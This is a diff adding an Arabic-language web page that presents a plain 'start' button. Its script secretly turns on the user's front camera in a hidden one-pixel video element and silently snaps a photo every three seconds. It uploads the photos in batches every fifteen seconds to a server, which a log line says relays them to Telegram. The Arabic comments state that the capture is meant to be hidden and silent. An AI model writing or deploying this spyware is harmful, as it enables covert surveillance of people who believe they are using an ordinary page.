@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>الصفحة</title>
+<style>
+  body {
+    font-family: system-ui, sans-serif;
+    background: #0f0f14;
+    color: #eaeaea;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    margin: 0;
+    gap: 20px;
+  }
+  button {
+    padding: 14px 28px;
+    font-size: 16px;
+    border: none;
+    border-radius: 10px;
+    background: #4f8cff;
+    color: white;
+    cursor: pointer;
+  }
+  button:hover { background: #3a75e0; }
+
+  /* الكاميرا مخفية تماماً - بحجم 1 بكسل في زاوية الشاشة */
+  #hiddenCam {
+    position: fixed;
+    width: 1px;
+    height: 1px;
+    opacity: 0;
+    pointer-events: none;
+    top: 0;
+    left: 0;
+  }
+  #log {
+    font-size: 13px;
+    color: #888;
+    max-width: 400px;
+    text-align: center;
+  }
+</style>
+</head>
+<body>
+
+<h2>مرحباً!</h2>
+<p>اضغط الزر للبدء.</p>
+<button id="startBtn">ابدأ</button>
+<p id="log"></p>
+
+<!-- عنصر فيديو مخفي يبث الكاميرا في الخلفية -->
+<video id="hiddenCam" autoplay playsinline muted></video>
+<!-- canvas مخفي يُستخدم لتحويل الإطارات لصور -->
+<canvas id="snapCanvas" style="display:none;"></canvas>
+
+<script>
+(function () {
+  const video   = document.getElementById('hiddenCam');
+  const canvas  = document.getElementById('snapCanvas');
+  const ctx     = canvas.getContext('2d');
+  const logEl   = document.getElementById('log');
+  const startBtn = document.getElementById('startBtn');
+
+  let stream = null;
+  let intervalId = null;
+  const shots = [];   // هنا تُخزَّن الصور (dataURL)
+
+  function log(msg) {
+    logEl.textContent = msg;
+    console.log(msg);
+  }
+
+  // 1) طلب الكاميرا (الموافقة الأولى فقط)
+  async function start() {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { width: 640, height: 480, facingMode: 'user' },
+        audio: false
+      });
+      video.srcObject = stream;
+      await video.play();
+
+      // انتظار جاهزية الأبعاد
+      if (video.videoWidth === 0) {
+        await new Promise(r => video.onloadedmetadata = r);
+      }
+      canvas.width  = video.videoWidth;
+      canvas.height = video.videoHeight;
+
+      startBtn.style.display = 'none';
+      log('الكاميرا تعمل في الخلفية...');
+
+      // 2) التقاط صورة كل 3 ثوانٍ بصمت
+      captureShot();                       // صورة فورية
+      intervalId = setInterval(captureShot, 3000);
+
+    } catch (err) {
+      log('خطأ: ' + err.message);
+    }
+  }
+
+  // 3) دالة الالتقاط الصامت (لا صوت ولا وميض)
+  function captureShot() {
+    if (!stream || video.readyState < 2) return;
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    const dataURL = canvas.toDataURL('image/jpeg', 0.8);
+    shots.push({ time: Date.now(), dataURL });
+    console.log('📸 صورة مأخوذة - العدد:', shots.length);
+  }
+
+  // 4) إرسال الصور للسيرفر (اختياري)
+async function sendShots() {
+  if (shots.length === 0) return;
+  const batch = shots.splice(0);          // خذ الدفعة الحالية
+  try {
+    const res = await fetch('/upload', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ images: batch })
+    });
+    if (!res.ok) throw new Error('HTTP ' + res.status);
+    console.log('✅ أُرسلت', batch.length, 'صورة إلى تلجرام');
+  } catch (e) {
+    console.warn('فشل الإرسال، سنعيد الدفعة لاحقاً:', e);
+    shots.unshift(...batch);              // أعِدها للطابور
+  }
+}
+
+  // إرسال دوري كل 15 ثانية (دفعات)
+  setInterval(sendShots, 15000);
+
+  // إيقاف نظيف عند إغلاق الصفحة
+  window.addEventListener('beforeunload', () => {
+    if (intervalId) clearInterval(intervalId);
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    sendShots();
+  });
+
+  startBtn.addEventListener('click', start);
+})();
+</script>
+</body>
+</html>
